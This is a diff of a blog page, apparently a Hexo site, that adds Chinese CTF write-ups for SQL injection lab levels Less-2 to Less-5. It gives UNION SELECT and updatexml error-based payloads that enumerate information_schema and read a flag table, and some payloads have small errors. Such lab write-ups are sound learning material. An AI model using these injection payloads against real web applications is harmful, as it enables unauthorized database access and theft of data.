@@ -13,10 +13,28 @@
 <meta property="og:site_name" content="王欣旖的博客">
 <meta property="og:description" content="less1. 步骤 1：判断注入类型 输入 ?id&#x3D;1&#39;，页面报错，说明存在单引号字符型注入； 试出回显位置：联合查询后，第 2、3 个位置可以回显内容（Login name、Password）。  步骤 2：查询所有数据库payload： 1?id&#x3D;-1&#x27; union select 1,group_concat(schema_name),3 from information_s">
 <meta property="og:locale" content="zh_CN">
+<meta property="og:image" content="https://wangxinyi137.github.io/2026/12/08/SQL%E6%B3%A8%E5%85%A5%E9%A2%98%E8%A7%A3/image-20261208220915091.png">
+<meta property="og:image" content="https://wangxinyi137.github.io/2026/12/08/SQL%E6%B3%A8%E5%85%A5%E9%A2%98%E8%A7%A3/image-20261208221927268.png">
+<meta property="og:image" content="https://wangxinyi137.github.io/2026/12/08/SQL%E6%B3%A8%E5%85%A5%E9%A2%98%E8%A7%A3/image-20261209084548649.png">
+<meta property="og:image" content="https://wangxinyi137.github.io/2026/12/08/SQL%E6%B3%A8%E5%85%A5%E9%A2%98%E8%A7%A3/image-20261209143124906.png">
+<meta property="og:image" content="https://wangxinyi137.github.io/2026/12/08/SQL%E6%B3%A8%E5%85%A5%E9%A2%98%E8%A7%A3/image-20261209085000182.png">
+<meta property="og:image" content="https://wangxinyi137.github.io/2026/12/08/SQL%E6%B3%A8%E5%85%A5%E9%A2%98%E8%A7%A3/image-20261209090744303.png">
+<meta property="og:image" content="https://wangxinyi137.github.io/2026/12/08/SQL%E6%B3%A8%E5%85%A5%E9%A2%98%E8%A7%A3/image-20261209091742864.png">
+<meta property="og:image" content="https://wangxinyi137.github.io/2026/12/08/SQL%E6%B3%A8%E5%85%A5%E9%A2%98%E8%A7%A3/SQL%E6%B3%A8%E5%85%A51/image-20261209144737959.png">
+<meta property="og:image" content="https://wangxinyi137.github.io/2026/12/08/SQL%E6%B3%A8%E5%85%A5%E9%A2%98%E8%A7%A3/SQL%E6%B3%A8%E5%85%A51/image-20261209145321379.png">
+<meta property="og:image" content="https://wangxinyi137.github.io/2026/12/08/SQL%E6%B3%A8%E5%85%A5%E9%A2%98%E8%A7%A3/SQL%E6%B3%A8%E5%85%A51/image-20261209145849880.png">
+<meta property="og:image" content="https://wangxinyi137.github.io/2026/12/08/SQL%E6%B3%A8%E5%85%A5%E9%A2%98%E8%A7%A3/SQL%E6%B3%A8%E5%85%A51/image-20261209150406817.png">
+<meta property="og:image" content="https://wangxinyi137.github.io/2026/12/08/SQL%E6%B3%A8%E5%85%A5%E9%A2%98%E8%A7%A3/SQL%E6%B3%A8%E5%85%A51/image-20261209150950156.png">
+<meta property="og:image" content="https://wangxinyi137.github.io/2026/12/08/SQL%E6%B3%A8%E5%85%A5%E9%A2%98%E8%A7%A3/SQL%E6%B3%A8%E5%85%A51/image-20261209152207126.png">
+<meta property="og:image" content="https://wangxinyi137.github.io/2026/12/08/SQL%E6%B3%A8%E5%85%A5%E9%A2%98%E8%A7%A3/image-20261210081540944.png">
+<meta property="og:image" content="https://wangxinyi137.github.io/2026/12/08/SQL%E6%B3%A8%E5%85%A5%E9%A2%98%E8%A7%A3/image-20261210083518020.png">
+<meta property="og:image" content="https://wangxinyi137.github.io/2026/12/08/SQL%E6%B3%A8%E5%85%A5%E9%A2%98%E8%A7%A3/image-20261210084037531.png">
+<meta property="og:image" content="https://wangxinyi137.github.io/2026/12/08/SQL%E6%B3%A8%E5%85%A5%E9%A2%98%E8%A7%A3/image-20261210092641740.png">
 <meta property="article:published_time" content="2026-12-08T09:04:58.000Z">
-<meta property="article:modified_time" content="2026-12-08T09:42:22.050Z">
+<meta property="article:modified_time" content="2026-12-10T01:27:20.466Z">
 <meta property="article:author" content="hahaha">
 <meta name="twitter:card" content="summary">
+<meta name="twitter:image" content="https://wangxinyi137.github.io/2026/12/08/SQL%E6%B3%A8%E5%85%A5%E9%A2%98%E8%A7%A3/image-20261208220915091.png">
   
     <link rel="alternate" href="/atom.xml" title="王欣旖的博客" type="application/atom+xml">
   
@@ -120,11 +138,104 @@
 <figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">?id=-1&#x27; union select 1,flag,3 from ctftraining.flag --+</span><br></pre></td></tr></table></figure>
 
 <p>页面回显拿到 flag，复制提交。</p>
+<p>less2.</p>
+<p>1.判断为数字型注入</p>
+<img src="/2026/12/08/SQL%E6%B3%A8%E5%85%A5%E9%A2%98%E8%A7%A3/image-20261208220915091.png" alt="image-20261208220915091" style="zoom:50%;" />
+
+<p>2.确定字段数量（字段为3）</p>
+<p>?id&#x3D;1 order by 1、order by 2、order by 3 试到报错，确定字段数量</p>
+<p>3.找回显位（确定回显位为2，3）</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">?id=-1 union select 1,2,3</span><br></pre></td></tr></table></figure>
+
+<img src="/2026/12/08/SQL%E6%B3%A8%E5%85%A5%E9%A2%98%E8%A7%A3/image-20261208221927268.png" alt="image-20261208221927268" style="zoom:25%;" />
+
+<p>4.找出有关flag的库（?id&#x3D;-1 union select 1,2,group_concat(schema_name) from information_schema.schemata，(用 information_schema.schemata 存所有库名，搭配 group_concat() 一次性拼在一起输出)） <img src="/2026/12/08/SQL%E6%B3%A8%E5%85%A5%E9%A2%98%E8%A7%A3/image-20261209084548649.png" alt="image-20261209084548649" style="zoom:50%;" /></p>
+<p>5.找ctftraining库里的表名（?id&#x3D;-1’ union select 1,group_concat(table_name),3 from information_schema.tables where table_schema&#x3D;’ctftraining’）</p>
+<img src="/2026/12/08/SQL%E6%B3%A8%E5%85%A5%E9%A2%98%E8%A7%A3/image-20261209143124906.png" alt="image-20261209143124906" style="zoom:25%;" />
+
+<p>或者直接读出所有表名找到有关flag的（?id&#x3D;-1 union select 1,2,group_concat(table_name) from information_schema.tables） </p>
+<img src="/2026/12/08/SQL%E6%B3%A8%E5%85%A5%E9%A2%98%E8%A7%A3/image-20261209085000182.png" alt="image-20261209085000182" style="zoom:25%;" />
+
+
+
+
+
+<p>6.去 <code>information_schema.columns</code> 系统表，查询表名叫 <code>flag</code> 的所有字段名称（?id&#x3D;-1 union select 1,2,column_name from information_schema.columns where table_name&#x3D;’flag’）</p>
+<img src="/2026/12/08/SQL%E6%B3%A8%E5%85%A5%E9%A2%98%E8%A7%A3/image-20261209090744303.png" alt="image-20261209090744303" style="zoom:25%;" />
+
+<p>6从 ctftraining 库的 flag 表中读出 flag 字段里存放的 flag 内容，放在第二个回显位展示</p>
+<img src="/2026/12/08/SQL%E6%B3%A8%E5%85%A5%E9%A2%98%E8%A7%A3/image-20261209091742864.png" alt="image-20261209091742864" style="zoom:25%;" />
+
+<p>综上：</p>
+<p>information_schema.tables：系统字典表，用来 “探路”，存所有库、表的元信息（表叫什么、属于哪个库），里面没有业务数据（flag、账号密码这些）。<br>• ctftraining.flag：业务表（题目表），是出题人自己建的表，里面存放真正要拿到的数据（flag 值）。<br>拆开对比</p>
+<ol>
+<li>information_schema.tables<br>◦ 身份：MySQL 自带的内置库中的系统表，所有 MySQL 都自带<br>◦ 存的内容：table_schema（库名）、table_name（表名），只是清单<br>◦ 用途：不知道表名的时候，先跑它，爆破出有哪些表<br>◦ 例子：select table_name from information_schema.tables where table_schema&#x3D;’ctftraining’ → 查出 ctftraining 下面有哪些表</li>
+<li>ctftraining.flag<br>◦ 身份：用户 &#x2F; 题目自己新建的普通业务表，不是自带的，名字随便起<br>◦ 存的内容：表里的字段和真实数据，比如 flag 字段的值 ctf{xxxx}<br>◦ 用途：已经知道库、表名字之后，直接读取 flag 答案<br>◦ 例子：select flag from ctftraining.flag → 拿 flag<br>流程上的关系（CTF 标准顺序）</li>
+<li>用 information_schema.schemata → 拿到全部库名，发现 ctftraining</li>
+<li>用 information_schema.tables → 在 ctftraining 库里面找到表名叫 flag</li>
+<li>用 information_schema.columns → 确认 flag 表里有字段 flag</li>
+<li>最后 select flag from ctftraining.flag → 读出最终 flag</li>
+</ol>
+<p>less3.</p>
+<p>1.判断为字符型注入</p>
+<p>2.‘）闭合方式</p>
+<p>3.判断列数为4（?id&#x3D;1’) order by 4–+）</p>
+<img src="SQL%E6%B3%A8%E5%85%A51/image-20261209144737959.png" alt="image-20261209144737959" style="zoom:25%;" />
+
+<p>4.判断显现位（？id&#x3D;-1’) union select 1,2,3 –+）</p>
+<img src="SQL%E6%B3%A8%E5%85%A51/image-20261209145321379.png" alt="image-20261209145321379" style="zoom:25%;" />
+
+<p>5.找flag有关的库名（?id&#x3D;-1’) union select 1,2,group_concat(schema_name) from information_schema.schemata –+）</p>
+<img src="SQL%E6%B3%A8%E5%85%A51/image-20261209145849880.png" alt="image-20261209145849880" style="zoom:25%;" />
+
+<p>6.找库里表名（?id&#x3D;-1’) union select 1,2,group_concat(table_name) from information_schema.tables where table_schema&#x3D;’ctftraining’ –+）</p>
+<img src="SQL%E6%B3%A8%E5%85%A51/image-20261209150406817.png" alt="image-20261209150406817" style="zoom:25%;" />
+
+<p>7.找表里列名（?id&#x3D;-1’） union select 1,group_concat(column_name),3 from information_schema.columns where table_schema&#x3D;’ctftraining’ and table_name&#x3D;’flag’ –+）</p>
+<img src="SQL%E6%B3%A8%E5%85%A51/image-20261209150950156.png" alt="image-20261209150950156" style="zoom:25%;" />
+
+<p>8.最后找到目标列的值（?id&#x3D;-1’） union select 1,flag,3 from ctftraining.flag –+）</p>
+<img src="SQL%E6%B3%A8%E5%85%A51/image-20261209152207126.png" alt="image-20261209152207126" style="zoom:25%;" />
+
+<p>注释：select 1,flag,3 里面的 flag<br>这是字段名：表里面那一列的名字就叫 flag，flag 的内容就存在这一列里。</p>
+<ol start="2">
+<li>from ctftraining.flag 这里的 flag<br>这是表名：ctftraining 是库名，. 是分隔；意思就是：去 ctftraining 这个库里，找一张名叫 flag 的表。</li>
+</ol>
+<p>less4.</p>
+<p>1</p>
+<p>2判断闭合方式</p>
+<p>测试 <code>?id=1&#39;</code>：单引号，页面不报错 → 不是单引号闭合。  </p>
+<p>测试 <code>?id=1&quot;</code>：出现 SQL 报错，报错信息里看到 <code>&quot;1&quot;&quot;)</code>，确认结构是 <code>(&quot;$id&quot;)</code>，需要用 <code>&quot;)</code> 闭合。</p>
+<p>验证闭合：<code>?id=1&quot;) --+</code>，页面正常，闭合成功。</p>
+<p>Less-4 的原始 SQL 是：<br>sql<br>￼<br>￼<br>SELECT * FROM users WHERE id&#x3D;(“$id”) LIMIT 0,1;<br>￼<br>• 传 id&#x3D;1’：<br>拼接之后变成 id&#x3D;(“1’”)。<br>里面的单引号只是普通字符串里的一个字符，没有破坏 SQL 的双引号语法结构，数据库可以正常解析这条语句，所以页面不报错。<br>• 传 id&#x3D;1”：<br>拼接后变成 id&#x3D;(“1””)。<br>第一个 “ 和前面的 (“ 配对闭合了，后面多出来一个 “，SQL 语法断裂，数据库抛出语法错误，页面就显示报错了。</p>
+<p>3.判断列数</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">?id=1&quot;) order by 4 --+</span><br></pre></td></tr></table></figure>
+
+<p>接下来同less3</p>
+<p>less5.</p>
+<p>找到所有库名（?id&#x3D;1’ and updatexml(1,concat(0x7e,(select group_concat(schema_name) from information_schema.schemata),0x7e),1)–+）</p>
+<img src="/2026/12/08/SQL%E6%B3%A8%E5%85%A5%E9%A2%98%E8%A7%A3/image-20261210081540944.png" alt="image-20261210081540944" style="zoom:25%;" />
+
+<p>找相应库中的表名（?id&#x3D;1’ and updatexml(1,concat(0x7e,substring((select group_concat(table_name) from information_schema.tables where table_schema&#x3D;’ctftraining’),1,30),0x7e),1)–+）</p>
+<img src="/2026/12/08/SQL%E6%B3%A8%E5%85%A5%E9%A2%98%E8%A7%A3/image-20261210083518020.png" alt="image-20261210083518020" style="zoom:25%;" />
+
+
+
+<p>找表里的列名（?id&#x3D;1’ and updatexml(1,concat(0x7e,substring((select group_concat(column_name) from information_schema.tables where table_schema&#x3D;’ctftraining’ and table_name&#x3D;’flag’),1,30),0x7e),1)–+）</p>
+<img src="/2026/12/08/SQL%E6%B3%A8%E5%85%A5%E9%A2%98%E8%A7%A3/image-20261210084037531.png" alt="image-20261210084037531" style="zoom:25%;" />
+
+
+
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">?id=1&#x27; and updatexml(1,concat(0x7e,substring((select flag from ctftraining.flag),1,30)),1)--+</span><br></pre></td></tr></table></figure>
+
+<img src="/2026/12/08/SQL%E6%B3%A8%E5%85%A5%E9%A2%98%E8%A7%A3/image-20261210092641740.png" alt="image-20261210092641740" style="zoom:25%;" />
+
+<p>后面如果 flag 太长被截断，就改成 <code>substring((select flag from ctftraining.flag),31,30)</code> 取下一段</p>
 
       
     </div>
     <footer class="article-footer">
-      <a data-url="https://wangxinyi137.github.io/2026/12/08/SQL%E6%B3%A8%E5%85%A5%E9%A2%98%E8%A7%A3/" data-id="cmxerdar00002j08f8mca3iyq" data-title="SQL注入题解" class="article-share-link"><span class="fa fa-share">分享</span></a>
+      <a data-url="https://wangxinyi137.github.io/2026/12/08/SQL%E6%B3%A8%E5%85%A5%E9%A2%98%E8%A7%A3/" data-id="cmxgvp1jl0003cc8f3t5ma56c" data-title="SQL注入题解" class="article-share-link"><span class="fa fa-share">分享</span></a>
       
       
       
